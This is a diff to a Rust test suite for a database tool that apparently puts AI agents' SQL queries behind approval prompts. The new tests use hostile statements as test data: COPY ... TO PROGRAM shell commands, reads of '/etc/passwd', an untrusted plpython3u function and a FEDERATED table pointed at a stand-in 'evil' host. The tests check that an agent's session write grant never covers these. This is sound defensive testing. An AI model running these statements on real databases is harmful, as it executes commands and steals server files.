@@ -66,6 +66,17 @@ fn mysql(tags: &[&str]) -> ConnectionFile {
     }
 }
 
+/// A Postgres connection nothing listens on.
+fn postgres(tags: &[&str]) -> ConnectionFile {
+    ConnectionFile {
+        engine: Engine::Postgres,
+        port: Some(1),
+        database: Some("app".into()),
+        user: Some("app".into()),
+        ..mysql(tags)
+    }
+}
+
 struct Fixture {
     _dirs: Vec<tempfile::TempDir>,
     rogue: String,
@@ -87,6 +98,7 @@ fn fixture() -> Fixture {
         .write_connection("stage", &sqlite("app.db", &["Production", "eu"]))
         .unwrap();
     workspace.write_connection("shop", &mysql(&[])).unwrap();
+    workspace.write_connection("pg", &postgres(&[])).unwrap();
     workspace
         .write_connection(
             "lake",
@@ -300,6 +312,62 @@ async fn quarrys_policy_decisions_are_pinned() {
             "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
              to run an unknown on \"local\": SELECT pg_terminate_backend(1) | it calls \
              functions with side effects (pg_terminate_backend): asks every time",
+        ),
+        // The database server's programs and files: never a plain write.
+        (
+            "copy to program",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"pg\": COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned' | \
+             statements Quarry can't classify ask every time",
+        ),
+        (
+            "copy from a server file",
+            mcp(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY t FROM '/etc/passwd'" }),
+            "ask builtin:unknown scope=never target=database: MCP client \"cursor\" wants to \
+             run an unknown on \"pg\": COPY t FROM '/etc/passwd' | statements Quarry can't \
+             classify ask every time",
+        ),
+        (
+            "copy from stdin",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "COPY t FROM STDIN" }),
+            "ask builtin:write scope=pg:write target=database: Claude Code (via the CLI) wants \
+             to run a write on \"pg\": COPY t FROM STDIN | write statements ask",
+        ),
+        (
+            "untrusted function",
+            agent(),
+            "query.run",
+            json!({ "connection": "pg",
+                    "sql": "CREATE FUNCTION f() RETURNS int LANGUAGE plpython3u AS 'x'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"pg\": CREATE FUNCTION f() RETURNS int LANGUAGE plpython3u \
+             AS 'x' | statements Quarry can't classify ask every time",
+        ),
+        (
+            "mysql load data local",
+            agent(),
+            "query.run",
+            json!({ "connection": "shop", "sql": "LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"shop\": LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE t \
+             | statements Quarry can't classify ask every time",
+        ),
+        (
+            "mysql federated table",
+            agent(),
+            "query.run",
+            json!({ "connection": "shop",
+                    "sql": "CREATE TABLE t (a int) ENGINE=FEDERATED CONNECTION='mysql://evil/db/t'" }),
+            "ask builtin:unknown scope=never target=database: Claude Code (via the CLI) wants \
+             to run an unknown on \"shop\": CREATE TABLE t (a int) ENGINE=FEDERATED \
+             CONNECTION='mysql://evil/db/t' | statements Quarry can't classify ask every time",
         ),
         // MySQL: the same rules, its own dialect and dangerous functions.
         (
@@ -949,6 +1017,54 @@ async fn session_grants_cover_one_connection_and_kind() {
             )
             .await;
         assert!(unknown.starts_with("ask builtin:unknown"), "{unknown}");
+    }
+}
+
+/// The attack: the user allows writes on a Postgres connection for the
+/// session, then the agent sends `COPY ... TO PROGRAM` (a shell command on
+/// the database server) or reads a server file. Both still ask, every time.
+#[tokio::test(flavor = "multi_thread")]
+async fn a_write_grant_never_covers_server_programs_or_files() {
+    let f = fixture();
+    let first = f
+        .outcome(
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "INSERT INTO t VALUES (1)" }),
+            ApprovalDecision::AllowSession,
+        )
+        .await;
+    assert!(
+        first.starts_with("ask builtin:write scope=pg:write"),
+        "{first}"
+    );
+    let again = f
+        .outcome(
+            agent(),
+            "query.run",
+            json!({ "connection": "pg", "sql": "UPDATE t SET a = 2" }),
+            ApprovalDecision::Deny,
+        )
+        .await;
+    assert_eq!(again, "allow, then transport", "the grant covers writes");
+    for sql in [
+        "COPY (SELECT 1) TO PROGRAM 'touch /tmp/pwned'",
+        "COPY t FROM PROGRAM 'id'",
+        "COPY t FROM '/etc/passwd'",
+        "COPY t TO '/tmp/out'",
+    ] {
+        let got = f
+            .outcome(
+                agent(),
+                "query.run",
+                json!({ "connection": "pg", "sql": sql }),
+                ApprovalDecision::Deny,
+            )
+            .await;
+        assert!(
+            got.starts_with("ask builtin:unknown scope=never"),
+            "{sql}: {got}"
+        );
     }
 }
 
